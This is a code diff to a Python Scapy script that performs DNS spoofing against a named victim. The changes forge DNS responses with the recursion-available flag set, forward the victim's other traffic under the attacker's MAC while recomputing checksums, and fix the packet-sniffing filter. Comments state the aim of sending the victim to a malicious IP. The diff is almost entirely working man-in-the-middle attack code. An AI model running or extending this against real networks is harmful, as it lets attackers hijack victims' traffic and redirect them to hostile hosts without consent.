@@ -60,6 +60,7 @@ def dns_callback(
     who_i_pretend_to_be_IP,
     victim_MAC,
     who_i_pretend_to_be_MAC,
+    my_MAC,
 ):
     if (
         packet.haslayer(DNS)
@@ -77,6 +78,7 @@ def dns_callback(
                 id=query.id,
                 qr=1,
                 aa=1,
+                ra=1,
                 rd=query.rd,
                 qd=query.qd,
                 an=DNSRR(
@@ -87,14 +89,23 @@ def dns_callback(
 
         send(response, verbose=False)
         print("DNS response sent!")
+    # In theory performing DNS spoofing does not require keeping traffic of packets
+    # however in reality why would you need to do DNS spoofing if the victim cant 
+    # access the malicious IP you have him
     else:
         packet[IP].src = victim_IP
-        packet[Ether].src = victim_MAC
+        packet[Ether].src = my_MAC
         packet[Ether].dst = who_i_pretend_to_be_MAC
+
+        # Del them so that scapy can recombute them becuase i am changing things
+        # and they are stale
+        del packet[IP].len
+        del packet[IP].chksum
+        del packet[UDP].len
+        del packet[UDP].chksum
 
         # Need to use sendp to not ignore that Ether layer.
         sendp(packet, verbose=False)
-        # TODO: redirect with impersonation
 
 
 # This works only if no DoT and no DNSSEC.
@@ -123,7 +134,7 @@ def dns_spoofing(dns_conf):
     # Apparently this also sniffs the packets i send so i get an inf sniffing if packets
     # I send so i need to handle it to not flood the network.
     sniff(
-        filter=f"udp port 53 and ether src {victim_MAC}",
+        filter=f"udp port 53 and ether src {dns_conf['victim_MAC']}",
         prn=lambda packet: dns_callback(
             packet,
             dns_conf["ip_to_redirect_to"],
@@ -132,6 +143,7 @@ def dns_spoofing(dns_conf):
             dns_conf["who_i_pretend_to_be_IP"],
             dns_conf["victim_MAC"],
             dns_conf["who_i_pretend_to_be_MAC"],
+            dns_conf["my_MAC"],
         ),
         store=0,
     )
